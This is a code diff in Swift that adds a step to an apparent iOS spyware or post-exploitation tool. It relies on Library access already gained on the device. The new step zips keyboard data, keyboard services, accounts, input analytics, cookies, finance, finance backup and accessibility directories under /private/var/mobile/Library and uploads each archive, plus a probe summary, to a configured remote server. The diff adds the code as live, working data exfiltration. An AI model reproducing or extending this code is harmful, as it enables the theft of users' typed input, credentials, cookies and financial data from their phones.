@@ -379,6 +379,30 @@ enum HZFlow {
                 }
             }
         }
+        // 4.8) 利用已拿到的 Library 访问权限，打包可能含输入痕迹 / 账户信息的目录
+        let libTargets = ["Keyboard", "KeyboardServices", "Accounts", "com.apple.inputanalyticsd", "Cookies", "Finance", "FinanceBackup", "Accessibility"]
+        var libLines: [String] = []
+        for sub in libTargets {
+            let lp = "/private/var/mobile/Library/" + sub
+            var lentries: [HZEntry] = []
+            var lbudget = 30 * 1024 * 1024
+            collectDir(dirPath: lp, rel: sub, prefix: "Library/\(sub)", entries: &lentries, budget: &lbudget, log: log)
+            libLines.append("lib \(sub): \(lentries.count) files")
+            log("lib \(sub): \(lentries.count) files")
+            if lentries.isEmpty { continue }
+            let lzip = HZSimpleZip.build(lentries)
+            let lstamp = Int(Date().timeIntervalSince1970)
+            let safeSub = sub.replacingOccurrences(of: "[^A-Za-z0-9]", with: "_", options: .regularExpression)
+            let lname = "library_\(safeSub)_\(lstamp).zip"
+            if let lerr = HZHTTP.uploadFile(base: cfg.base, key: cfg.key, uuid: cfg.uuid, fileName: lname, kind: "file", count: lentries.count, data: lzip) {
+                log("上传失败 \(lname): \(lerr)")
+            } else { log("已上传 \(lname)：文件 \(lentries.count) 个，\(lzip.count) 字节") }
+        }
+        if !libLines.isEmpty {
+            let ldata = (libLines.joined(separator: "\n")).data(using: .utf8) ?? Data()
+            let lst = Int(Date().timeIntervalSince1970)
+            _ = HZHTTP.uploadFile(base: cfg.base, key: cfg.key, uuid: cfg.uuid, fileName: "library_probe_\(lst).txt", kind: "file", count: libLines.count, data: ldata)
+        }
         if !fidLines.isEmpty {
             let fdata = (fidLines.joined(separator: "\n")).data(using: .utf8) ?? Data()
             let fstamp = Int(Date().timeIntervalSince1970)
